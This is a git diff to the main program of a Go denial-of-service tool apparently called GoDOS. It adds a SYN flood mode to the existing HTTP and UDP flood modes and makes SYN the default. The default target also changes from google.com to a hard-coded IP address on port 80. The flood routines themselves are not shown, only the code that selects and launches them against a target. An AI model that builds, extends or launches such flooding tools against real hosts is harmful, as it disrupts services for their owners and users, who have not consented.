@@ -6,12 +6,14 @@ import (
 	"os"
 
 	"github.com/cowsaymoe/GoDOS/pkg/httpFlood"
+	synFlood "github.com/cowsaymoe/GoDOS/pkg/syn_flood"
 	udpFlood "github.com/cowsaymoe/GoDOS/pkg/udp_flood"
 )
 
 func main() {
-	attackmethod := flag.String("m", "HTTP", "Attack method")
-	target := flag.String("t", "http://google.com/", "Target")
+	attackmethod := flag.String("m", "SYN", "Attack method")
+	target := flag.String("t", "206.189.184.37", "Target")
+	port := flag.Int("p", 80, "Port")
 	httpmethod := flag.String("ht", "GET", "HTTP method")
 	requests := flag.Int("r", 100, "Number of requests")
 	reqsize := flag.Int("s", 10, "Request size")
@@ -22,8 +24,10 @@ func main() {
 	// check for attack type
 	if *attackmethod == "HTTP" {
 		httpFlood.HTTPflood(*target, *httpmethod, *requests, *reqsize)
-	} else if os.Args[1] == "udp" {
-		udpFlood.DOS(os.Args[2], 6)
+	} else if *attackmethod == "udp" {
+		udpFlood.DOS(*target, 6)
+	} else if *attackmethod == "SYN" {
+		synFlood.DOS(*target, *port, 1)
 	} else {
 		print("Invalid attack type")
 		os.Exit(1)
